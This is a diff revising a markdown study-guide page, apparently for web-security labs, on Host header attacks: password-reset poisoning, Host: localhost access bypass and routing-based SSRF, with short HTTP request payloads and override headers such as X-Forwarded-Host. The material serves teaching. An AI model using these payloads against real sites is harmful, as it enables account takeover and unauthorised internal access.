@@ -1,10 +1,10 @@
 # Host Header Attacks
 
-[← Back to index](../README.md) · Stage 1 (non-interactive foothold)
+[← Back to index](../README.md) · Stage 1 (non-interactive foothold) · Read the [mindset page](../methodology/mindset.md) first.
 
-Apps often trust the Host header to build links or route — which lets you poison password-reset emails, bypass access controls, or reach internal systems.
+**Why it exists:** the `Host` header tells a server which site you want — but apps also *reuse* it to build absolute links (password-reset emails), make routing decisions, or as an access signal. Since the Host is attacker-controlled, any of those uses is exploitable: you poison a reset link to point at your server, bypass a Host-based access check, or make the front-end route your request internally.
 
-> **The one rule:** First establish that the app actually *uses* your Host value (a link, a redirect, a routing decision). Only then does changing it matter. If a flat Host change is rejected, reach for the override headers.
+> **The one rule:** first establish that the app actually *uses* your Host value — in a link, a redirect, or a routing decision. Only then does changing it matter. If the front-end rejects a wrong Host, reach for the override headers.
 
 ## Decision tree
 
@@ -14,7 +14,7 @@ flowchart TD
   B -->|rejected| O["Try override headers"]
   O --> B
   B -->|yes| C{"Where is it used?"}
-  C -->|in reset email link| PR["Password reset poisoning"]
+  C -->|in a reset email link| PR["Password reset poisoning"]
   C -->|in an access check| AB["Auth bypass (Host: localhost)"]
   C -->|in server-side routing| SS["Routing-based SSRF"]
   PR --> WIN["Account / internal access"]
@@ -22,45 +22,47 @@ flowchart TD
   SS --> WIN
 ```
 
-## 1. Test the trust
+## 1. Test the trust — why first
 
+**Why:** changing the Host only matters if the app *uses* it somewhere. Change it and look for your value in the response (a link, a redirect) or a behaviour change. If a flat change is rejected by the front-end, the back-end often still trusts an override header:
 ```http
 Host: EXPLOIT
-# if rejected, override headers the back-end may trust:
+# if rejected, try the overrides the back-end may trust:
 X-Forwarded-Host: EXPLOIT
 X-Host: EXPLOIT
-# duplicate Host / absolute-URL request line / line-wrapping
+# or a duplicate Host / absolute-URL request line / line-wrapping
 ```
 
-## 2. Password reset poisoning
+## 2. Password reset poisoning — why it works
 
+**Why:** the reset email builds its link from the Host header (`https://<Host>/reset?token=...`). Poison the Host → the token-bearing link points at **your** server → you capture the token from your exploit-server access log when the link is generated/clicked.
 ```http
 POST /forgot-password
 Host: EXPLOIT
 ...
 username=carlos
-# reset link -> https://EXPLOIT/reset?token=... ; read it from your access log
 ```
 
 ## 3. Authentication / access bypass
 
+**Why:** some apps grant extra trust to requests that look *internal* — spoof the Host to an internal name and the check passes:
 ```http
 GET /admin
-Host: localhost          # app grants admin to "internal"-looking requests
+Host: localhost
 ```
 
 ## 4. Routing-based SSRF
 
+**Why:** if the front-end uses the Host to decide where to forward the request, you aim it at an internal system or Collaborator:
 ```http
 Host: 192.168.0.1
-Host: ID.COLLAB          # confirm routing reaches you
-GET https://192.168.0.1/admin HTTP/1.1   # absolute URL in the request line
+Host: ID.COLLAB          # confirm the front-end connects out based on Host
 ```
 
-## Troubleshooting
+## Failure modes
 
-- **Host change rejected** → `X-Forwarded-Host`/`X-Host`, duplicate Host, absolute request-line URL, line-wrapping.
-- **Reflected but no reset link** → confirm the reset flow emails a link built from Host; check your exploit-server log.
-- **Auth bypass ignored** → try exact internal hostnames (localhost, 127.0.0.1, an intranet name).
-- **No routing change** → combine with Collaborator to see if the front-end connects out based on Host.
-- **Caching interferes** → Host-based poisoning can also feed [web cache poisoning](web-cache-poisoning.md).
+- **Host change rejected** → use `X-Forwarded-Host`/`X-Host`, a duplicate Host, an absolute request-line URL, or line-wrapping — the back-end often trusts what the front-end rejected.
+- **Reflected but no reset link** → confirm the reset flow actually *emails a link built from Host*; check your exploit-server log after triggering it.
+- **Auth bypass ignored** → try the exact internal hostnames the app would trust (`localhost`, `127.0.0.1`, an intranet name).
+- **No routing change** → combine with Collaborator to see whether the front-end connects out based on Host.
+- Host-based reflection can also feed [web cache poisoning](web-cache-poisoning.md) — the two overlap.
